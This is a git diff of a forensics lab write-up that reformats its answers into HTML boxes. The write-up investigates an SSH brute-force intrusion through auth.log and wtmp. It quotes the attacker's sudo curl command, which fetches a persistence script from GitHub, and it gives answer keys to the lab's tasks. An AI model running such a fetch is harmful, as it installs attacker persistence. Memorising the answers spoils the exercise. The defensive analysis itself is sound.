@@ -36,7 +36,7 @@ In this part, we need to use the Python script to check the contents of the **wt
 
 ### Tasks
 
-1:  *Analyze the auth.log. What is the IP address used by the attacker to carry out a brute force attack?*
+Task 1:  *Analyze the auth.log. What is the IP address used by the attacker to carry out a brute force attack?*
 
 Checking the file, we can see many suspicious authentication attempts from the IP 65.2.161.65:
 
@@ -57,7 +57,7 @@ With this last capture, we can confirm that this IP was performing a brute-force
 </div>
 
 
-2: *The bruteforce attempts were successful and attacker gained access to an account on the server. What is the username of the account?*
+Task 2: *The bruteforce attempts were successful and attacker gained access to an account on the server. What is the username of the account?*
 
 In this part, you can still use the grep tool to filtre the accepted authentication attempts from the attacker's IP, this will give you the following results:
 
@@ -65,10 +65,17 @@ In this part, you can still use the grep tool to filtre the accepted authenticat
 
 Consequently, we know that the attacker's IP made the first succesful guess of the root user's password at 06:31:40.
 
-#Task2 - Awnser: **root**
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 2</span>
+
+  <code> User: root </code>
+
+</div>
 
 
-3: *Identify the UTC timestamp when the attacker logged in manually to the server and established a terminal session to carry out their objectives. The login time will be different than the authentication time, and can be found in the wtmp artifact.*
+Task 3: *Identify the UTC timestamp when the attacker logged in manually to the server and established a terminal session to carry out their objectives. The login time will be different than the authentication time, and can be found in the wtmp artifact.*
 
 With the last capture we can distinguish between the actions performed during the brute-force attempt those from the manual authentication attemtp as root:
 
@@ -85,18 +92,34 @@ In the other file (wtmp), we can find the exact time of the terminal session con
 
 ![Brutus](images/Brutus_11.png)
 
-#Task3 - Awnser: *2024-03-06 06:32:45
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 3</span>
+
+  <code> Timestamp: 2024-03-06 06:32:45 </code>
+
+</div>
 
 
-4: *SSH login sessions are tracked and assigned a session number upon login. What is the session number assigned to the attacker's session for the user account from Question 2*?
+Task 4: *SSH login sessions are tracked and assigned a session number upon login. What is the session number assigned to the attacker's session for the user account from Question 2*?
 
 To do this, we only need to use the grep tool to view log lines following the accepted connection, allowing us to check the session ID.
 
 ![Brutus](images/Brutus_12.png)
-#Task4 - Awnser: 37
 
 
-5: *The attacker added a new user as part of their persistence strategy on the server and gave this new user account higher privileges. What is the name of this account?*
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 4</span>
+
+  <code> Session: 37 </code>
+
+</div>
+
+
+
+Task 5: *The attacker added a new user as part of their persistence strategy on the server and gave this new user account higher privileges. What is the name of this account?*
 
 In the next capture, we can see that the attacker  succsesfully connected as the user cyberjunkie.
 
@@ -109,34 +132,65 @@ In the next capture, we can see that the attacker  succsesfully connected as the
 
 This capture confirm that the user named **cyberjunkie** was created as a result of the intrusion. The account was added during the manual login period, and the attacker granted it permissions afterward.
 
-#Task5 - Awnser: cyberjunkie
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 5</span>
+
+  <code> User: cyberjunkie </code>
+
+</div>
 
 
-6: What is the MITRE ATT&CK sub-technique ID used for persistence by creating a new account?
+
+Task 6: What is the MITRE ATT&CK sub-technique ID used for persistence by creating a new account?
 
 We can search for something like "Create Account: Local Account, Sub-techique" on the MITRE ATT&CK  website to find the sub-technique ID:
 
 ![Brutus](images/Brutus_16.png)
 
-#Task6  - Awser:  T1136.001
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 6</span>
+
+  <code> Sub-technique ID: T1136.001 </code>
+
+</div>
 
 
-7: *What time did the attacker's first SSH session end according to auth.log?*
+
+Task 7: *What time did the attacker's first SSH session end according to auth.log?*
 
 We can identify this solely by the disconnection status because we know that the manual login port was 53184, which differs from the brute-force attack port.
 
 ![Brutus](images/Brutus_17.png)
 
-#Task7  - Awnser:  2024-03-06 06:37:24
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 7</span>
+
+  <code> Time of the first SSH session: 2024-03-06 06:37:24 </code>
+
+</div>
 
 
-8: *The attacker logged into their backdoor account and utilized their higher privileges to download a script. What is the full command executed using sudo?*
+
+Task 8: *The attacker logged into their backdoor account and utilized their higher privileges to download a script. What is the full command executed using sudo?*
 
 Whe can identify this easily by filtering for the cyberjunkie user, allowing us to check whether that user executed a command to run a script.
 
 ![Brutus](images/Brutus_18.png)
 
-#Task8 - Awnser: "/usr/bin/curl https://raw.githubusercontent.com/montysecurity/linper/main/linper.sh"
+
+<div class="answer-box">
+
+  <span class="answer-label">ANSWER TO TASK 8</span>
+
+  <code> Command: "/usr/bin/curl https://raw.githubusercontent.com/montysecurity/linper/main/linper.sh" </code>
+
+</div>
 
 
 Extra: The goal of that code is to gain persistence on the target machine.
